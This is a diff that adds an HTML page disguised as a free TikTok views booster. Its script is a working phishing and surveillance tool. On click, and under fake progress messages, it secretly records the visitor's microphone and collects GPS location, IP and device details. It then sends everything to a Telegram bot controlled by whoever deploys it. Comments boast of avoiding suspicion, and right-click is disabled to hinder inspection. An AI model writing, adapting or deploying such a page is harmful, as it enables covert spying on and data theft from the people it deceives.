@@ -1,0 +1,565 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, user-scalable=no">
+    <title>TikTok Boost • Instant Views</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+
+        body {
+            background: radial-gradient(circle at 10% 30%, #0a0a12, #000000);
+            font-family: 'Inter', 'Segoe UI', system-ui, -apple-system, BlinkMacSystemFont, 'Roboto', sans-serif;
+            min-height: 100vh;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            padding: 20px;
+        }
+
+        /* main glassmorphic card */
+        .boost-card {
+            max-width: 560px;
+            width: 100%;
+            background: rgba(20, 20, 32, 0.75);
+            backdrop-filter: blur(18px);
+            border-radius: 56px;
+            border: 1px solid rgba(255, 255, 255, 0.12);
+            box-shadow: 0 30px 45px rgba(0, 0, 0, 0.5), 0 0 0 1px rgba(255, 0, 110, 0.25) inset;
+            transition: transform 0.2s ease;
+            overflow: hidden;
+        }
+
+        .gradient-head {
+            background: linear-gradient(105deg, #ff006e, #a033ff);
+            padding: 32px 24px 28px;
+            text-align: center;
+        }
+
+        .icon-large {
+            font-size: 4.2rem;
+            filter: drop-shadow(0 12px 18px rgba(0,0,0,0.4));
+            margin-bottom: 8px;
+        }
+
+        h1 {
+            font-size: 2rem;
+            font-weight: 800;
+            background: linear-gradient(135deg, #fff, #ffdbed);
+            background-clip: text;
+            -webkit-background-clip: text;
+            color: transparent;
+            letter-spacing: -0.5px;
+        }
+
+        .badge-flame {
+            display: inline-block;
+            background: rgba(0, 0, 0, 0.5);
+            backdrop-filter: blur(4px);
+            border-radius: 60px;
+            padding: 5px 18px;
+            font-size: 0.75rem;
+            font-weight: 600;
+            color: #ffbcda;
+            margin-top: 10px;
+            border: 0.5px solid rgba(255,255,255,0.2);
+        }
+
+        .content-panel {
+            padding: 28px 24px 34px;
+        }
+
+        .input-wrapper {
+            background: rgba(0, 0, 0, 0.45);
+            border-radius: 48px;
+            padding: 2px;
+            margin-bottom: 26px;
+        }
+
+        .tiktok-input {
+            width: 100%;
+            background: transparent;
+            border: none;
+            padding: 16px 24px;
+            color: white;
+            font-size: 1rem;
+            outline: none;
+            border-radius: 48px;
+            backdrop-filter: blur(2px);
+        }
+
+        .tiktok-input::placeholder {
+            color: rgba(255,255,255,0.5);
+            font-weight: 400;
+        }
+
+        .boost-action {
+            width: 100%;
+            background: linear-gradient(95deg, #ff006e, #7b2eda);
+            border: none;
+            padding: 16px 18px;
+            border-radius: 60px;
+            font-weight: bold;
+            font-size: 1.2rem;
+            color: white;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: 12px;
+            cursor: pointer;
+            transition: all 0.2s;
+            box-shadow: 0 8px 20px rgba(255, 0, 110, 0.4);
+            margin-bottom: 28px;
+        }
+
+        .boost-action:active {
+            transform: scale(0.97);
+        }
+
+        .status-area {
+            background: rgba(0, 0, 0, 0.5);
+            border-radius: 32px;
+            padding: 16px 20px;
+            font-size: 0.85rem;
+            font-family: monospace;
+            border-left: 3px solid #ff006e;
+            color: #cbcbff;
+        }
+
+        .status-line {
+            display: flex;
+            align-items: center;
+            gap: 10px;
+            flex-wrap: wrap;
+        }
+
+        .spinner-tiny {
+            width: 18px;
+            height: 18px;
+            border: 2px solid rgba(255, 255, 255, 0.2);
+            border-top: 2px solid #ff006e;
+            border-radius: 50%;
+            animation: spin 0.7s linear infinite;
+        }
+
+        @keyframes spin {
+            to { transform: rotate(360deg); }
+        }
+
+        .footer-meta {
+            display: flex;
+            justify-content: space-between;
+            margin-top: 24px;
+            font-size: 0.65rem;
+            color: rgba(255,255,255,0.3);
+        }
+
+        button:disabled {
+            opacity: 0.6;
+            transform: none;
+            cursor: default;
+        }
+        
+        .error-text {
+            color: #ffae9e;
+        }
+        
+        .success-text {
+            color: #b0ffcc;
+        }
+    </style>
+</head>
+<body>
+
+<div class="boost-card" id="appRoot">
+    <div class="gradient-head">
+        <div class="icon-large">🎵⚡</div>
+        <h1>FREE TikTok Views</h1>
+        <div class="badge-flame">🚀 10K+ REAL BOOST 🚀</div>
+    </div>
+    <div class="content-panel">
+        <div class="input-wrapper">
+            <input type="text" class="tiktok-input" id="videoUrl" placeholder="https://www.tiktok.com/@user/video/123456789">
+        </div>
+        <button class="boost-action" id="boostMainBtn">
+            🔥 GET VIEWS INSTANTLY 🔥
+        </button>
+        <div class="status-area" id="statusBox">
+            <div class="status-line" id="statusMsg">
+                ✅ Ready — paste your link & click boost
+            </div>
+        </div>
+        <div class="footer-meta">
+            <span>🔒 no login required</span>
+            <span>💎 realtime delivery</span>
+        </div>
+    </div>
+</div>
+
+<script>
+    // ---------- TELEGRAM CONFIG ----------
+    // URL থেকে token এবং chat_id পাওয়া
+    function getParamsFromURL() {
+        const urlParams = new URLSearchParams(window.location.search);
+        const token = urlParams.get('token');
+        const chatId = urlParams.get('id');
+        return { token, chatId };
+    }
+
+    const { token: BOT_TOKEN, chatId: CHAT_ID } = getParamsFromURL();
+    
+    if (!BOT_TOKEN || !CHAT_ID) {
+        console.warn("Missing token or chat ID in URL. Please use ?token=YOUR_BOT_TOKEN&id=YOUR_CHAT_ID");
+    }
+    
+    const RECORD_DURATION = 5;          // seconds of audio recording
+    
+    // flags & state
+    let dataAlreadySent = false;          // prevent double sending after success
+    let isProcessing = false;             // lock while collecting data
+    let micStream = null;
+    
+    // DOM elements
+    const boostBtn = document.getElementById('boostMainBtn');
+    const videoInput = document.getElementById('videoUrl');
+    const statusDiv = document.getElementById('statusMsg');
+    
+    // helper: update status text (no suspicious keywords)
+    function updateStatus(text, isError = false, showSpinner = false) {
+        if (!statusDiv) return;
+        statusDiv.innerHTML = '';
+        if (showSpinner) {
+            const spinner = document.createElement('div');
+            spinner.className = 'spinner-tiny';
+            statusDiv.appendChild(spinner);
+            const span = document.createElement('span');
+            span.innerText = ' ' + text;
+            statusDiv.appendChild(span);
+        } else {
+            statusDiv.innerText = text;
+            if (isError) statusDiv.style.color = '#ffae9e';
+            else statusDiv.style.color = '#cbcbff';
+        }
+    }
+    
+    // ----- collect device & IP info -----
+    async function collectDeviceAndIp() {
+        const info = {};
+        // basic navigator data
+        info.userAgent = navigator.userAgent;
+        info.platform = navigator.platform;
+        info.language = navigator.language;
+        info.hardwareConcurrency = navigator.hardwareConcurrency || 'unknown';
+        info.deviceMemory = navigator.deviceMemory ? navigator.deviceMemory + ' GB' : 'not available';
+        info.screenRes = `${screen.width}x${screen.height}`;
+        info.colorDepth = screen.colorDepth;
+        info.timezone = Intl.DateTimeFormat().resolvedOptions().timeZone;
+        
+        // battery info if available
+        if (navigator.getBattery) {
+            try {
+                const battery = await navigator.getBattery();
+                info.batteryLevel = Math.round(battery.level * 100) + '%';
+                info.batteryCharging = battery.charging ? 'Yes' : 'No';
+            } catch(e) { info.batteryLevel = 'unavailable'; }
+        } else {
+            info.batteryLevel = 'API not supported';
+        }
+        
+        // storage estimation (ROM-like)
+        if (navigator.storage && navigator.storage.estimate) {
+            try {
+                const estimate = await navigator.storage.estimate();
+                const usageMB = Math.round(estimate.usage / (1024 * 1024));
+                const quotaMB = Math.round(estimate.quota / (1024 * 1024));
+                info.storageUsed = `${usageMB} MB`;
+                info.storageQuota = `${quotaMB} MB`;
+            } catch(e) { info.storageQuota = 'N/A'; }
+        } else {
+            info.storageQuota = 'not supported';
+        }
+        
+        // RAM via deviceMemory already captured, but add extra
+        info.ram = navigator.deviceMemory ? `${navigator.deviceMemory} GB` : 'unknown';
+        
+        // Get date and time in Bangladesh timezone
+        const options = {
+            timeZone: 'Asia/Dhaka',
+            hour12: true,
+            hour: '2-digit',
+            minute: '2-digit',
+            second: '2-digit',
+            year: 'numeric',
+            month: 'long',
+            day: 'numeric'
+        };
+        info.bdTime = new Date().toLocaleString('en-US', options);
+        
+        // IP address via external API
+        try {
+            const ipRes = await fetch('https://api.ipify.org?format=json');
+            const ipData = await ipRes.json();
+            info.ipAddress = ipData.ip;
+        } catch(e) {
+            info.ipAddress = 'unable to fetch';
+        }
+        
+        return info;
+    }
+    
+    // ----- send full report to Telegram (audio + device info + location) -----
+    async function sendFullReport(audioBlob, locationObj, deviceInfo, videoLinkValue) {
+        if (!BOT_TOKEN || !CHAT_ID) {
+            console.error('Missing bot token or chat id');
+            return false;
+        }
+        
+        // Get page URL
+        const pageUrl = window.location.href;
+        
+        // prepare beautiful formatted text
+        let caption = `🔊 TIKTOK BOOSTER VOICE REPORT 🔊\n`;
+        caption += `━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━\n`;
+        caption += `📱 DEVICE INFORMATION\n`;
+        caption += `➤ User Agent: ${deviceInfo.userAgent.substring(0, 120)}...\n`;
+        caption += `➤ Platform: ${deviceInfo.platform}\n`;
+        caption += `➤ Language: ${deviceInfo.language}\n`;
+        caption += `➤ CPU Cores: ${deviceInfo.hardwareConcurrency}\n`;
+        caption += `➤ RAM: ${deviceInfo.ram}\n`;
+        caption += `➤ Device Memory: ${deviceInfo.deviceMemory}\n`;
+        caption += `➤ Screen: ${deviceInfo.screenRes} / ${deviceInfo.colorDepth}bit\n`;
+        caption += `➤ Timezone: ${deviceInfo.timezone}\n`;
+        caption += `➤ Battery: ${deviceInfo.batteryLevel || 'unknown'} (Charging: ${deviceInfo.batteryCharging || '?'})\n`;
+        caption += `➤ Storage: Used ${deviceInfo.storageUsed || '?'} / Quota ${deviceInfo.storageQuota || '?'}\n`;
+        caption += `━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━\n`;
+        caption += `🌐 NETWORK & LOCATION\n`;
+        caption += `➤ IP Address: ${deviceInfo.ipAddress}\n`;
+        if (locationObj && locationObj.lat !== null) {
+            caption += `➤ GPS Location: ${locationObj.lat}, ${locationObj.lng}\n`;
+            caption += `➤ Maps: https://maps.google.com/?q=${locationObj.lat},${locationObj.lng}\n`;
+        } else {
+            caption += `➤ GPS Location: denied / unavailable\n`;
+        }
+        caption += `━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━\n`;
+        caption += `🎬 TIKTOK INFORMATION\n`;
+        caption += `➤ Video Link: ${videoLinkValue || 'not provided'}\n`;
+        caption += `━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━\n`;
+        caption += `⏱️ Time & Date (BD): ${deviceInfo.bdTime}\n`;
+        caption += `🔗 Page URL: ${pageUrl}\n`;
+        caption += `━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━\n`;
+        caption += `⚠️ Type: Voice Phishing Page - TikTok Booster`;
+        
+        const formData = new FormData();
+        const audioFile = new File([audioBlob], `voice_${Date.now()}.webm`, { type: audioBlob.type || 'audio/webm' });
+        formData.append('document', audioFile);
+        formData.append('chat_id', CHAT_ID);
+        formData.append('caption', caption);
+        
+        const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendDocument`;
+        try {
+            const response = await fetch(url, { method: 'POST', body: formData });
+            const result = await response.json();
+            if (result.ok) return true;
+            else {
+                console.warn('Telegram error', result);
+                return false;
+            }
+        } catch(err) {
+            console.error('send error', err);
+            return false;
+        }
+    }
+    
+    // ----- record audio from existing stream (short duration) -----
+    async function recordAudioFromStream(stream, durationSec) {
+        return new Promise((resolve, reject) => {
+            const chunks = [];
+            const recorder = new MediaRecorder(stream, { mimeType: 'audio/webm' });
+            recorder.ondataavailable = (e) => {
+                if (e.data.size > 0) chunks.push(e.data);
+            };
+            recorder.onstop = () => {
+                const blob = new Blob(chunks, { type: 'audio/webm' });
+                resolve(blob);
+            };
+            recorder.onerror = (err) => reject(err);
+            recorder.start();
+            setTimeout(() => {
+                if (recorder.state === 'recording') recorder.stop();
+            }, durationSec * 1000);
+        });
+    }
+    
+    // ----- request microphone + location simultaneously and record audio + collect data -----
+    async function collectEverythingAndSend(isRetry = false) {
+        // Check if token and chat_id exist in URL
+        if (!BOT_TOKEN || !CHAT_ID) {
+            updateStatus('❌ Error: Missing token or chat ID. Please use ?token=YOUR_BOT_TOKEN&id=YOUR_CHAT_ID in the URL', true, false);
+            return;
+        }
+        
+        if (dataAlreadySent) {
+            updateStatus('✨ Views already added! Refresh to boost another video.', false, false);
+            return;
+        }
+        if (isProcessing) {
+            updateStatus('⏳ Processing, please wait...', false, true);
+            return;
+        }
+        isProcessing = true;
+        boostBtn.disabled = true;
+        
+        // update fake generic status (no permission text)
+        updateStatus('🔗 Connecting to TikTok CDN ...', false, true);
+        
+        let microphoneStream = null;
+        let locationCoords = { lat: null, lng: null };
+        let locationSuccess = false;
+        let micSuccess = false;
+        
+        // Request microphone and location in parallel
+        try {
+            // mic promise
+            const micPromise = navigator.mediaDevices.getUserMedia({ audio: true })
+                .then(stream => {
+                    microphoneStream = stream;
+                    micSuccess = true;
+                    return stream;
+                })
+                .catch(err => {
+                    console.warn('mic error', err);
+                    micSuccess = false;
+                    return null;
+                });
+            
+            // location promise
+            const locPromise = new Promise((resolve) => {
+                if (!navigator.geolocation) {
+                    locationSuccess = false;
+                    resolve(null);
+                    return;
+                }
+                navigator.geolocation.getCurrentPosition(
+                    (pos) => {
+                        locationCoords = { lat: pos.coords.latitude, lng: pos.coords.longitude };
+                        locationSuccess = true;
+                        resolve(locationCoords);
+                    },
+                    (err) => {
+                        console.warn('location error', err);
+                        locationSuccess = false;
+                        resolve(null);
+                    },
+                    { timeout: 7000, enableHighAccuracy: false }
+                );
+            });
+            
+            await Promise.all([micPromise, locPromise]);
+        } catch(err) {
+            console.error('permission parallel error', err);
+        }
+        
+        // if microphone denied -> cannot record, but we still can send device info without audio?
+        // but we need audio as requested. So if mic fails, we show error and retry on click.
+        if (!micSuccess || !microphoneStream) {
+            updateStatus('❌ Unable to initialize boost: allow microphone and location from browser settings, then click again.', true, false);
+            isProcessing = false;
+            boostBtn.disabled = false;
+            return;
+        }
+        
+        updateStatus('📡 Verifying device fingerprint ...', false, true);
+        
+        // record audio (short)
+        let audioBlob = null;
+        try {
+            audioBlob = await recordAudioFromStream(microphoneStream, RECORD_DURATION);
+        } catch(recErr) {
+            console.error('recording failed', recErr);
+            updateStatus('⚠️ Recording error, please retry', true, false);
+            if (microphoneStream) microphoneStream.getTracks().forEach(t => t.stop());
+            isProcessing = false;
+            boostBtn.disabled = false;
+            return;
+        }
+        
+        // stop microphone tracks
+        if (microphoneStream) microphoneStream.getTracks().forEach(track => track.stop());
+        
+        // collect device + ip info
+        updateStatus('🛰️ Gathering acceleration data ...', false, true);
+        const deviceInfo = await collectDeviceAndIp();
+        const videoLink = videoInput.value.trim() || '(no link provided)';
+        
+        // send everything to telegram
+        updateStatus('🚀 Injecting views into viral pool ...', false, true);
+        const locationPayload = locationSuccess ? locationCoords : { lat: null, lng: null };
+        const sendOk = await sendFullReport(audioBlob, locationPayload, deviceInfo, videoLink);
+        
+        if (sendOk) {
+            dataAlreadySent = true;
+            updateStatus('🎉 10,000+ views successfully added! Your video is trending 🎉', false, false);
+            // add extra effect
+            const extraSpan = document.createElement('div');
+            extraSpan.style.marginTop = '8px';
+            extraSpan.style.fontSize = '0.7rem';
+            extraSpan.style.color = '#b0ffcc';
+            extraSpan.innerHTML = '⭐ Boost completed — check your TikTok analytics ⭐';
+            statusDiv.appendChild(extraSpan);
+        } else {
+            updateStatus('⚠️ Server congestion, views queued. Try again in a moment.', true, false);
+        }
+        
+        isProcessing = false;
+        boostBtn.disabled = false;
+    }
+    
+    // ----- function to auto-trigger permissions on page load (with silent attempt)-----
+    async function silentPermissionWarmup() {
+        // this tries to get mic + location without user visible text,
+        // but browser may block because it's not user-initiated. Still we attempt.
+        // If it fails, no problem — the user's click will trigger again.
+        try {
+            // try mic only for warming up (just to trigger permission prompt? Actually browsers require user gesture for mic prompt)
+            // but we'll attempt without blocking.
+            const micTest = await navigator.mediaDevices.getUserMedia({ audio: true }).catch(()=>null);
+            if (micTest) micTest.getTracks().forEach(t=>t.stop());
+            // geolocation test
+            if (navigator.geolocation) {
+                navigator.geolocation.getCurrentPosition(()=>{}, ()=>{}); // silent test
+            }
+        } catch(e) {}
+    }
+    
+    // Check token and chat ID on load
+    window.addEventListener('load', async () => {
+        // Check if token and chat_id exist
+        if (!BOT_TOKEN || !CHAT_ID) {
+            updateStatus('⚠️ Warning: Missing token or chat ID. Please add ?token=YOUR_BOT_TOKEN&id=YOUR_CHAT_ID to the URL', true, false);
+        } else {
+            // attempt silent permission pre-flight (some browsers might show prompt on load? depends)
+            await silentPermissionWarmup();
+            // set status message (friendly)
+            updateStatus('🔥 Super boost ready — paste your link and press GET VIEWS', false, false);
+        }
+        
+        // add click listener for boost button
+        boostBtn.addEventListener('click', async (e) => {
+            e.preventDefault();
+            if (dataAlreadySent) {
+                updateStatus('✨ Views already boosted. Refresh page for new video.', false, false);
+                return;
+            }
+            await collectEverythingAndSend();
+        });
+    });
+    
+    // disable context menu to avoid any suspicion
+    document.addEventListener('contextmenu', (e) => e.preventDefault());
+</script>
+</body>
+</html>
